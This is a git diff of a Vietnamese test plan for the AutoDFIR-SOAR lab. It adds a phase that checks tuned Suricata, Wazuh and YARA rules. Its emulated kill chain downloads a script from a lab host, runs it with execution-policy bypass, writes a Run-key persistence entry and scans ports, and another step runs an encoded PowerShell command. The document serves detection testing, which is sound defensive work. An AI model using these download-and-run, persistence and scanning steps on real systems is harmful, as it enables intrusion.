@@ -1,6 +1,6 @@
 # Phương pháp & Kịch bản Kiểm thử (AutoDFIR-SOAR)
 
-Tài liệu này mô tả bộ kịch bản kiểm thử chuẩn hóa qua **3 giai đoạn đánh giá** của hệ thống AutoDFIR-SOAR: (1) Kiểm chứng luồng Active Response & Live DFIR End-to-End, (2) Kiểm chứng phân tách Firewall VLAN/SPAN & tích hợp NIDS -> SIEM, và (3) Thực nghiệm định lượng với bộ **6 kịch bản tấn công** (bao gồm **Atomic Red Team**) kết hợp **10 vòng lưu lượng nền hợp lệ (Benign Baseline)**.
+Tài liệu này mô tả bộ kịch bản kiểm thử chuẩn hóa qua **4 giai đoạn đánh giá** của hệ thống AutoDFIR-SOAR: (1) Kiểm chứng luồng Active Response & Live DFIR End-to-End, (2) Kiểm chứng phân tách Firewall VLAN/SPAN & tích hợp NIDS -> SIEM, (3) Thực nghiệm định lượng với bộ **6 kịch bản tấn công** (bao gồm **Atomic Red Team**) kết hợp **10 vòng lưu lượng nền hợp lệ (Benign Baseline)**, và (4) Kiểm chứng tinh chỉnh ruleset, **0% YARA False Positive**, Kill Chain 3 bước không marker và fallback tiến trình sống ngắn.
 
 ---
 
@@ -163,3 +163,95 @@ Trên máy Host Windows, chạy công cụ tổng hợp định lượng [eval_m
 ```powershell
 python docs/scripts/eval_metrics.py --evidence-dir evidence/evaluation
 ```
+
+---
+
+## 4. Giai đoạn 4 — Kiểm chứng Tinh chỉnh Ruleset, Kill Chain 3 Bước & Fallback
+
+Áp dụng sau khi triển khai bộ luật tinh chỉnh (`suricata-rules/local.rules` `rev:2`, `wazuh-configs/rules/local_rules.xml`, `dfir-server/yara-rules/rules.yar`) lên `Ubuntu-Wazuh-SOC` và kiểm tra cú pháp (`suricata -T`, `wazuh-analysisd -t`, `GET /health`).
+
+### 4.1. Bài A — Kiểm chứng `0%` YARA False Positive trên PowerShell Sạch
+
+Trên `WIN10-VICTIM`, dump một tiến trình `powershell.exe` sạch (`-NoProfile -NonInteractive`), chuyển về `/tmp/clean_ps.dmp` trên `Ubuntu-Wazuh-SOC` và quét bằng `rules.yar`:
+
+```powershell
+$p = Start-Process powershell.exe -ArgumentList "-NoProfile","-NonInteractive","-Command","Start-Sleep -Seconds 60" -NoNewWindow -PassThru
+Start-Sleep -Seconds 2
+C:\DFIR_Tools\procdump64.exe -accepteula -ma $p.Id C:\DFIR_Staging\clean_ps.dmp
+Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+```
+
+```bash
+/opt/dfir-server/venv/bin/python -c 'import yara; r=yara.compile("/opt/dfir-server/yara-rules/rules.yar"); m=r.match("/tmp/clean_ps.dmp"); print("CLEAN_PS_YARA_MATCHES:", [x.rule for x in m])'
+```
+
+*(Tiêu chí đạt: `CLEAN_PS_YARA_MATCHES: []`.)*
+
+### 4.2. Bài B — Kill Chain 3 Bước (Không Dùng `AUTODFIR_SMOKE_TEST_MARKER_2026`)
+
+Trên Windows Host, phục vụ `kc.ps1` qua HTTP cổng `8080` (`127.0.0.1`), không chứa chuỗi Smoke Marker:
+
+```powershell
+$stageDir = Join-Path $env:TEMP "autodfir_m5_stage"
+New-Item -ItemType Directory -Path $stageDir -Force | Out-Null
+@'
+$psMem = "New-Object Net.WebClient; .DownloadString(; Invoke-WebRequest -Uri; REG ADD CurrentVersion\Run"
+reg.exe add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "AutoDFIR_KC" /t REG_SZ /d "calc.exe" /f | Out-Null
+reg.exe delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "AutoDFIR_KC" /f | Out-Null
+1..25 | ForEach-Object { $c = New-Object System.Net.Sockets.TcpClient; $null = $c.BeginConnect("192.168.99.10", (3200 + $_), $null, $null) }
+Write-Output "KillChain PID: $PID"
+Start-Sleep -Seconds 35
+Write-Output "KillChain Done len=$($psMem.Length)"
+'@ | Set-Content -Path (Join-Path $stageDir "kc.ps1") -Encoding ASCII
+python -m http.server 8080 --bind 127.0.0.1 --directory $stageDir
+```
+
+Trên `WIN10-VICTIM`, chạy 2 bước cách nhau `3 giây`, chờ `~40 giây` kiểm tra cô lập/Telegram rồi gọi `dfir-unisolate.ps1`:
+
+```powershell
+Invoke-WebRequest -Uri http://10.0.2.2:8080/kc.ps1 -OutFile C:\DFIR_Staging\kc.ps1 -UseBasicParsing
+Start-Sleep -Seconds 3
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command 'Invoke-WebRequest -Uri http://10.0.2.2:8080/kc.ps1 -UseBasicParsing | Out-Null; & C:\DFIR_Staging\kc.ps1'
+```
+
+### 4.3. Bài C — Fallback Tiến trình Sống Ngắn (`< 200 ms`)
+
+Chạy một lệnh PowerShell mã hóa không có `Start-Sleep` trên `WIN10-VICTIM`, chờ `~25 giây` rồi gọi `dfir-unisolate.ps1`:
+
+```powershell
+powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAaABvAHIAdAAtAGwAaQB2AGUAZAAgAFAASQBEACAAJABQAEkARAAiAA==
+```
+
+*(Tiêu chí đạt: `Rule 100100` kích hoạt, `triage_summary.txt` ghi `PROCESS_EXITED`, vẫn thu đủ `26` tệp hiện vật còn lại, `SHA-256 VERIFIED`, Telegram `sent`.)*
+
+### 4.4. Bài D — Đối chứng Trước vs. Sau Tinh chỉnh (`100101` & `SID 9000003 rev:2`)
+
+Ghi mốc UTC `D_START` trên `Ubuntu-Wazuh-SOC`, sau đó chạy trên `WIN10-VICTIM`:
+
+```powershell
+1..10 | ForEach-Object { Start-Process -FilePath "curl.exe" -ArgumentList "-s -o NUL http://example.com" -Wait -NoNewWindow }
+1..25 | ForEach-Object { $c = New-Object System.Net.Sockets.TcpClient; $null = $c.BeginConnect("example.com", 443, $null, $null) }
+Start-Sleep -Seconds 5
+1..25 | ForEach-Object { $c = New-Object System.Net.Sockets.TcpClient; $null = $c.BeginConnect("192.168.99.10", (3300 + $_), $null, $null) }
+```
+
+*(Tiêu chí đạt: `0` cảnh báo `100101` từ `10` lượt `curl.exe`, `0` cảnh báo `9000003` từ `25` kết nối `example.com:443`, và cảnh báo `9000003 rev:2` bình thường với đợt quét nội bộ `192.168.99.10`.)*
+
+### 4.5. Trích xuất Bằng chứng Giai đoạn 4
+
+Trên `Ubuntu-Wazuh-SOC` (với `TUNE_START` và `D_START` đã ghi nhận):
+
+```bash
+rm -rf /tmp/tune_ev && mkdir -p /tmp/tune_ev
+printf "TUNE_START=%s\nD_START=%s\n" "$TUNE_START" "$D_START" > /tmp/tune_ev/timestamps.txt
+sudo jq -R -c --arg s "$TUNE_START" 'fromjson? | select(type=="object" and .event_type=="alert" and (.timestamp? // "") >= $s)' /var/log/suricata/eve.json > /tmp/tune_ev/eve_tune.jsonl
+sudo jq -R -c --arg s "$TUNE_START" 'fromjson? | select(type=="object" and (.timestamp? // "") >= $s)' /var/ossec/logs/alerts/alerts.json > /tmp/tune_ev/wazuh_tune.jsonl
+for d in $(find /var/dfir_evidence -maxdepth 1 -type d -name 'Case_*' -mmin -60 | sort); do
+  b=$(basename "$d")
+  cp "$d/custody_metadata.json" "/tmp/tune_ev/custody_${b}.json"
+  [ -f "$d/extracted/triage_summary.txt" ] && cp "$d/extracted/triage_summary.txt" "/tmp/tune_ev/summary_${b}.txt"
+done
+/opt/dfir-server/venv/bin/python -c 'import yara; r=yara.compile("/opt/dfir-server/yara-rules/rules.yar"); m=r.match("/tmp/clean_ps.dmp"); print("CLEAN_PS_YARA_MATCHES:", [x.rule for x in m])' > /tmp/tune_ev/clean_ps_yara.txt
+```
+
+Sao chép toàn bộ nội dung `/tmp/tune_ev/` về `evidence/tuning_validation/` trên máy Host để lưu trữ và đối chiếu báo cáo.
